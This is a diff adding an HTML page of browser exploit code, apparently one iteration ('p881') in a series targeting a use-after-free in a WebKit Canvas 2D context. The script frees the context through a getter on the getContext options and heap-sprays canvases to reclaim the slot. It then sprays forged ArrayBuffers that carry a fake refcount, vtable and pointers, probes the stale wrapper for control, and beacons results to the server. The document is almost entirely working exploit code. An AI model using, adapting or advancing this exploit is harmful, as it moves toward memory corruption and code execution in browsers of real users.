@@ -1,0 +1,136 @@
+<!DOCTYPE html>
+<html><body style="background:#111;color:#0f0;font-family:monospace;white-space:pre-wrap;font-size:12px">
+<script>
+'use strict';
+// p881 — Canvas2D context-forged-internals: the p599 FontFace TWO-PHASE
+// redirect applied to the Canvas UAF slot (the first time this is tried
+// on the CanvasRenderingContext2D rather than on the CSSFontFace).
+//
+// The freed 768B CanvasRenderingContext2D slot is reclaimed with
+// ArrayBuffers whose content FORGES JSC internal state:
+//   +0x00 = refcount = 1 (mark as alive for GC)
+//   +0x08 = fake vtable (the dispatch path)
+//   +0x10 = fake m_canvas (the canvas pointer)
+//   +0x18 = fake m_stateStack (the state-stack pointer)
+//
+// If the stale wrapper dispatches a SEMANTIC READ through the forged
+// chunk, the fake vtable is dereferenced → crash = control confirmed
+// OR if the read SUCCEEDS, the forged canvas/state pointer is the
+// data-source → the state-stack's real address is exposed.
+var out = document.body;
+function say(m){ out.textContent += '\n' + m; }
+function bk(tag,d){ try{ new Image().src='/beacon/p881-'+tag+'-'+encodeURIComponent(d)+'&t='+Date.now(); }catch(e){} say('['+tag+'] '+d); }
+
+function forgeBuf(fill, offsetStart){
+  // 768B ArrayBuffer mimicking CanvasRenderingContext2D internals
+  var ab = new ArrayBuffer(768);
+  var u8 = new Uint8Array(ab);
+  var dv = new DataView(ab);
+  // +0x00 refcount = 1
+  dv.setUint32(0, 1, true);
+  // +0x08 vtable = fill value (won't be a real pointer, but we want to
+  // see if the semantic read path derefs it)
+  dv.setUint32(8, fill, true);
+  dv.setUint32(12, fill, true);
+  // +0x10 m_canvas ptr
+  dv.setUint32(16, fill, true);
+  dv.setUint32(20, fill, true);
+  // +0x18 m_stateStack ptr
+  dv.setUint32(24, fill, true);
+  dv.setUint32(28, fill, true);
+  // fill the rest with distinct pattern
+  for (var z = 32; z < 768; z++) u8[z] = (fill + z) & 0xFF;
+  return u8;
+}
+
+function main(){
+  bk('BOOT', 'Canvas2D forged internals');
+
+  // 1. reproduce the Canvas UAF pair (p812 law)
+  var c = document.createElement('canvas');
+  c.width = 48; c.height = 1;
+  var stale = null;
+  var opts = {};
+  Object.defineProperty(opts, 'alpha', {get: function(){
+    stale = c.getContext('2d'); return true;
+  }});
+  c.getContext('bitmaprenderer', opts);
+  if (!stale){ bk('FAIL', 'no-stale'); return; }
+  var ctxs = [];
+  for (var i = 0; i < 300; i++){
+    var sc = document.createElement('canvas');
+    sc.width = 48; sc.height = 1;
+    var sx = sc.getContext('2d');
+    sx.lineWidth = 9999.99;
+    ctxs.push({canvas: sc, ctx: sx});
+  }
+  var lw1; try{ lw1 = stale.lineWidth; }catch(e){ lw1 = -1; }
+  if (Math.abs(lw1 - 9999.99) >= 0.01){ bk('FAIL', 'no-reclaim'); return; }
+  for (var i2 = 0; i2 < ctxs.length; i2++) ctxs[i2].ctx.lineWidth = 1000 + i2;
+  var lw2; try{ lw2 = stale.lineWidth; }catch(e){ lw2 = -1; }
+  var idx = Math.round(lw2) - 1000;
+  if (!(idx >= 0 && idx < ctxs.length)){ bk('FAIL', 'no-alias'); return; }
+  var alias = ctxs[idx].ctx;
+  var aliasCanvas = ctxs[idx].canvas;
+  bk('S1-OK', 'aliasIdx=' + idx);
+
+  // 2. write sentinel values so we can IDENTIFY which fields get
+  //    consumed by the forge attempt
+  try{ alias.lineWidth = 2222.2222; }catch(e){}
+  try{ alias.setTransform(11.1, 22.2, 33.3, 44.4, 55.5, 66.6); }catch(e){}
+
+  // 3. FORGE: allocate forged 768B chunks (attempt to reclaim the
+  //    context backing with our controlled content)
+  var forgedABs = [];
+  for (var f = 0; f < 64; f++){
+    var forged = forgeBuf(0x4100 + f, f);
+    forgedABs.push(forged);
+  }
+  bk('FORGED', forgedABs.length + ' forged 768B chunks allocated');
+
+  // 4. DISPATCH: trigger the semantic read through the stale wrapper
+  //    — this SHOULD deref whatever is at the +0x08 (vtable) offset
+  //    in the freed chunk. If our forged chunk was reclaimed there,
+  //    the dispatch follows our fake vtable → CRASH = control confirmed
+  var dispatchOK = false;
+  try{
+    var readlw = stale.lineWidth;
+    bk('DISPATCH', 'stale.lineWidth after forge: ' + readlw);
+    dispatchOK = true;
+  }catch(e){
+    bk('DISPATCH-ERR', 'threw: ' + String(e).slice(0, 80) + ' ← fake-vtable deref!');
+  }
+  try{
+    var rt = stale.getTransform();
+    bk('DISPATCH2', 'stale.getTransform after forge: a=' + rt.a + ' f=' + rt.f);
+  }catch(e){
+    bk('DISPATCH2-ERR', 'threw: ' + String(e).slice(0, 80) + ' ← second deref!');
+  }
+
+  // 5. CHECK the forged buffers — did any of them get MODIFIED by the
+  //    engine? If a forged chunk's bytes changed without us writing,
+  //    the engine WROTE into it — meaning it consumed our forged chunk
+  //    as a real object (the reclaim landed inside our controlled bytes)
+  for (var f2 = 0; f2 < forgedABs.length; f2++){
+    var fv = forgedABs[f2];
+    var nz = 0, changed = 0;
+    for (var z = 32; z < 768; z++){
+      var expect = (0x4100 + f2 + z) & 0xFF;
+      if (fv[z] !== 0) nz++;
+      if (fv[z] !== expect) changed++;
+    }
+    if (changed > 0){
+      bk('EAT', 'forged chunk f=' + f2 + ' changed-bytes=' + changed +
+         ' — the engine consumed our forged chunk!');
+    }
+  }
+
+  // 6. process alive check
+  try{ bk('ALIVE', 'UA=' + navigator.userAgent.slice(0, 30)); }catch(e){}
+
+  bk('DONE', 'forged-internals probe complete');
+}
+main();
+</script>
+</body>
+</html>
